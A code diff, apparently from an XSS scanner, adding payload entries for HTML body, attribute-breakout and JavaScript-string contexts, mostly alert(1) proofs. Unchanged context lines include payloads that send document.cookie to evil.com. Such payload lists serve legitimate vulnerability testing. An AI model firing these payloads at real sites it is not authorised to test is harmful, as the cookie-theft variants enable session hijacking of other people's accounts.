@@ -25,6 +25,17 @@ HTML_BODY_PAYLOADS: list[XssPayload] = [
     XssPayload("<img src=x:alert(alt) onerror=eval(src) alt=xss>", "html_body", "Img eval-based onerror"),
     XssPayload("<script>fetch('http://evil.com/?'+document.cookie)</script>", "html_body", "Cookie exfiltration via fetch"),
     XssPayload("<script>console.log('XSS')</script>", "html_body", "Stealth console.log (stored XSS)"),
+    XssPayload("<svg/onload=alert(1)>", "html_body", "SVG onload without space (slash form)"),
+    XssPayload("<ScRiPt>alert(1)</ScRiPt>", "html_body", "Mixed-case script tag"),
+    XssPayload("<video src=1 onerror=alert(1)>", "html_body", "Video src onerror handler"),
+    XssPayload("<input autofocus onfocus=alert(1)>", "html_body", "Input autofocus onfocus handler"),
+    XssPayload("<img src=x onerror=alert('XSS');>", "html_body", "Img onerror with quoted alert", tier="deep"),
+    XssPayload(
+        '<image xlink:href="http://127.0.0.1/x.svg">',
+        "html_body",
+        "SVG image xlink:href remote SVG",
+        tier="deep",
+    ),
 ]
 
 ATTR_BREAKOUT_PAYLOADS: list[XssPayload] = [
@@ -33,6 +44,10 @@ ATTR_BREAKOUT_PAYLOADS: list[XssPayload] = [
     XssPayload('"><script>alert(1)</script>', "html_attr", "Tag close + script injection"),
     XssPayload('" autofocus onfocus=alert(1) "', "html_attr", "Autofocus onfocus handler"),
     XssPayload('" onclick=alert(1)//<button \' onclick=alert(1)//> */ alert(1)//', "html_attr", "Polyglot across contexts"),
+    XssPayload('"><svg onload=alert(1)>', "html_attr", "Double-quote breakout into svg onload"),
+    XssPayload('" autofocus onfocus="alert(1)', "html_attr", "Attribute injection autofocus onfocus"),
+    XssPayload('"><img src=x onerror=alert(1)>', "html_attr", "Double-quote breakout into img onerror"),
+    XssPayload('" onmouseover="alert(1)', "html_attr", "Attribute injection onmouseover", tier="deep"),
 ]
 
 JS_STRING_PAYLOADS: list[XssPayload] = [
@@ -42,6 +57,7 @@ JS_STRING_PAYLOADS: list[XssPayload] = [
     XssPayload("</script><script>alert(1)</script>", "js_string", "Script tag close + open", tier="fast"),
     XssPayload("';document.location='http://evil.com/?'+document.cookie//", "js_string", "Cookie steal via JS breakout"),
     XssPayload("';fetch('http://evil.com/?c='+document.cookie)//", "js_string", "Cookie steal via fetch breakout"),
+    XssPayload("\\';alert(1)//", "js_string", "Escaped single-quote JS string breakout"),
 ]
 
 URL_CONTEXT_PAYLOADS: list[XssPayload] = [
